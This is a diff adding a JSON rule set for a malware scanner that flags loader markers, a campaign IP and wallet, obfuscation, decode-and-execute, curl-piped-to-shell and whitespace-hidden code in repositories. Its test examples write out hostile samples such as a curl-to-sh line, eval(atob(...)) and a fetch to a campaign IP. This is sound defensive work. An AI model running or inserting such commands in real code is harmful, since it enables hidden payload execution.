@@ -1,0 +1,331 @@
+{
+  "version": 1,
+  "rules": [
+    {
+      "flags": "",
+      "include": [],
+      "exclude": [],
+      "threats": [
+        "T1"
+      ],
+      "id": "RS-001",
+      "title": "Known loader payload marker",
+      "kind": "content",
+      "severity": "critical",
+      "confidence": "high",
+      "action": "block",
+      "pattern": "global\\[.?_V.?\\]|global\\.[a-z] ?= ?.[A-Za-z0-9]{1,3}-[0-9]{3,5}-[0-9]|global\\[.?[a-z].?\\] ?= ?require",
+      "why": "Matches the global-variable loader pattern used by fake-recruiter / take-home malware to stash and run a remote payload.",
+      "shouldMatch": [
+        {
+          "text": "global['_V'] = '8-123-1';"
+        },
+        {
+          "text": "global['r'] = require;"
+        }
+      ],
+      "shouldNotMatch": [
+        {
+          "text": "globalThis.value = 1;"
+        },
+        {
+          "text": "const globalCount = 3;"
+        }
+      ]
+    },
+    {
+      "flags": "",
+      "include": [],
+      "exclude": [],
+      "threats": [
+        "T1"
+      ],
+      "id": "RS-002",
+      "title": "Known malware infrastructure indicator",
+      "kind": "content",
+      "severity": "critical",
+      "confidence": "high",
+      "action": "block",
+      "pattern": "193\\.247\\.144|0x1eEf0849EDa15d87f64e51C73C8442Cf3c8bCEF3|/0x/(cls|ls)\\b",
+      "why": "Contains an IP range, wallet address or URL path tied to a known payload-delivery campaign.",
+      "shouldMatch": [
+        {
+          "text": "fetch('http://193.247.144.9/x')"
+        },
+        {
+          "text": "GET /0x/cls HTTP/1.1"
+        }
+      ],
+      "shouldNotMatch": [
+        {
+          "text": "fetch('https://api.example.com/v1')"
+        }
+      ]
+    },
+    {
+      "flags": "",
+      "include": [],
+      "exclude": [],
+      "threats": [
+        "T1"
+      ],
+      "id": "RS-003",
+      "title": "Blockchain RPC endpoint referenced in code",
+      "kind": "content",
+      "severity": "medium",
+      "confidence": "low",
+      "action": "warn",
+      "pattern": "blastapi\\.io|eth\\.drpc\\.org|ethereum-rpc\\.publicnode\\.com",
+      "why": "Some malware reads its next-stage address from a public blockchain RPC. These hosts are also legitimate, so on its own this is only a hint: check whether the project is actually a web3 app.",
+      "shouldMatch": [
+        {
+          "text": "const rpc = 'https://eth.drpc.org';"
+        }
+      ],
+      "shouldNotMatch": [
+        {
+          "text": "const rpc = 'https://rpc.example.org';"
+        }
+      ]
+    },
+    {
+      "flags": "",
+      "include": [],
+      "exclude": [],
+      "threats": [
+        "T1",
+        "T3"
+      ],
+      "id": "RS-004",
+      "title": "Obfuscated code pattern",
+      "kind": "content",
+      "severity": "high",
+      "confidence": "medium",
+      "action": "quarantine",
+      "pattern": "(\\\\u00[0-9a-fA-F]{2}){6,}|\"[a-z]{3,8}\"\\.split\\(\"\"\\)\\.reverse\\(\\)\\.join\\(\"\"\\)|_0x[0-9a-f]{4,6}\\(|String\\.fromCharCode\\([^)]*\\^",
+      "why": "Long unicode-escape runs, reversed-string tricks, obfuscator-style identifiers or XOR-decoded strings are used to hide what code does.",
+      "shouldMatch": [
+        {
+          "text": "var s = \"\\u0041\\u0042\\u0043\\u0044\\u0045\\u0046\";"
+        },
+        {
+          "text": "var x = _0x4f2a(12);"
+        },
+        {
+          "text": "String.fromCharCode(c ^ 5)"
+        }
+      ],
+      "shouldNotMatch": [
+        {
+          "text": "const name = \"hello world\";"
+        },
+        {
+          "text": "const _0xbuffer = 1;"
+        }
+      ]
+    },
+    {
+      "flags": "",
+      "include": [],
+      "exclude": [],
+      "threats": [
+        "T1",
+        "T3"
+      ],
+      "id": "RS-005",
+      "title": "Decode-and-execute",
+      "kind": "content",
+      "severity": "high",
+      "confidence": "high",
+      "action": "quarantine",
+      "pattern": "eval\\(atob|eval\\(Buffer",
+      "why": "Decoding a string and executing it immediately is the standard way to run a hidden payload.",
+      "shouldMatch": [
+        {
+          "text": "eval(atob('YWxlcnQoMSk='))"
+        },
+        {
+          "text": "eval(Buffer.from(x,'base64').toString())"
+        }
+      ],
+      "shouldNotMatch": [
+        {
+          "text": "atob('abc')"
+        },
+        {
+          "text": "evaluate(buffer)"
+        }
+      ]
+    },
+    {
+      "flags": "",
+      "include": [],
+      "exclude": [
+        "**/__tests__/**",
+        "**/test/**",
+        "**/tests/**",
+        "**/*.test.*",
+        "**/*.spec.*"
+      ],
+      "threats": [
+        "T1",
+        "T3"
+      ],
+      "id": "RS-006",
+      "title": "Dynamic code constructor",
+      "kind": "content",
+      "severity": "high",
+      "confidence": "medium",
+      "action": "quarantine",
+      "pattern": "new Function\\((?![\"']return this[\"']\\))",
+      "why": "new Function() builds and runs code from a string. Common in malware loaders; skipped in test files where it is often legitimate. The ubiquitous bundler shim new Function(\"return this\")() (finds the global object) is ignored.",
+      "shouldMatch": [
+        {
+          "text": "const f = new Function('return 1');",
+          "path": "src/index.js"
+        }
+      ],
+      "shouldNotMatch": [
+        {
+          "text": "const f = new Function('return 1');",
+          "path": "test/run.test.js"
+        },
+        {
+          "text": "function newFunction() {}",
+          "path": "src/a.js"
+        },
+        {
+          "text": "try{return this||new Function(\"return this\")()}catch(e){}",
+          "path": "static/vendor/bundle.js"
+        }
+      ]
+    },
+    {
+      "flags": "",
+      "include": [],
+      "exclude": [],
+      "threats": [
+        "T1",
+        "T2",
+        "T3"
+      ],
+      "id": "RS-007",
+      "title": "Shell or process execution from code or scripts",
+      "kind": "content",
+      "severity": "medium",
+      "confidence": "low",
+      "action": "warn",
+      "pattern": "node -e|node --eval|child_process.*(exec|spawn)|(curl|wget)[^|]*\\| *(sh|bash|node)\\b|base64 (-d|--decode)",
+      "why": "Running shell commands, piping downloads into a shell, or decoding base64 on the command line is how loaders fetch and start a payload. Plenty of normal build tooling does this too, so review the context.",
+      "shouldMatch": [
+        {
+          "text": "curl -s http://x.example/i | sh"
+        },
+        {
+          "text": "const { exec } = require('child_process'); // child_process exec"
+        },
+        {
+          "text": "echo aGk= | base64 -d"
+        }
+      ],
+      "shouldNotMatch": [
+        {
+          "text": "curl -o file.zip https://example.com/file.zip"
+        }
+      ]
+    },
+    {
+      "flags": "",
+      "include": [
+        "**/package.json",
+        "**/*config.{js,mjs,cjs,ts,mts}",
+        "**/*rc.{js,mjs,cjs,ts,mts}",
+        "**/.eslintrc.js",
+        "**/api.js",
+        "**/init",
+        "src/*.{js,mjs,cjs}"
+      ],
+      "exclude": [
+        "**/assets/**",
+        "**/vendor/**",
+        "**/external/**",
+        "**/third-party/**",
+        "**/third_party/**",
+        "**/public/**",
+        "**/static/**",
+        "**/*.min.*"
+      ],
+      "threats": [
+        "T1",
+        "T3"
+      ],
+      "id": "RS-008",
+      "title": "Very long line in a config file",
+      "kind": "content",
+      "severity": "high",
+      "confidence": "medium",
+      "action": "quarantine",
+      "pattern": ".",
+      "minLineLength": 1000,
+      "why": "Config files are normally short, readable lines. A 1000+ character line is a common place to hide an obfuscated payload.",
+      "shouldMatch": [
+        {
+          "text": "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx",
+          "path": "postcss.config.js"
+        }
+      ],
+      "shouldNotMatch": [
+        {
+          "text": "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx",
+          "path": "public/app.min.js"
+        },
+        {
+          "text": "short line",
+          "path": "postcss.config.js"
+        }
+      ]
+    },
+    {
+      "flags": "",
+      "include": [
+        "**/*.{js,mjs,cjs,jsx,ts,tsx,mts,cts,sh,py,php,rb}",
+        "**/package.json"
+      ],
+      "exclude": [],
+      "threats": [
+        "T1",
+        "T3"
+      ],
+      "id": "RS-009",
+      "title": "Code hidden after a long run of whitespace",
+      "kind": "content",
+      "severity": "high",
+      "confidence": "high",
+      "action": "quarantine",
+      "pattern": "[^\\s]\\s{40,}[^\\s]",
+      "minLineLength": 200,
+      "why": "Padding a line with dozens of spaces pushes the real code off-screen so reviewers never see it. Only checked in code and config files; padded tables in docs and data files are normal.",
+      "shouldMatch": [
+        {
+          "text": "const a = 1;                                                                                                                                                                                                                            require('x')"
+        }
+      ],
+      "shouldNotMatch": [
+        {
+          "text": "const a = 1;    // normal"
+        },
+        {
+          "text": "a          bcccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccc"
+        },
+        {
+          "text": "| a                                                            | bcccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccc",
+          "path": "README.md"
+        },
+        {
+          "text": "\"name\": \"x\"                                                                                ,cccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccccc",
+          "path": "data/records.json"
+        }
+      ]
+    }
+  ]
+}
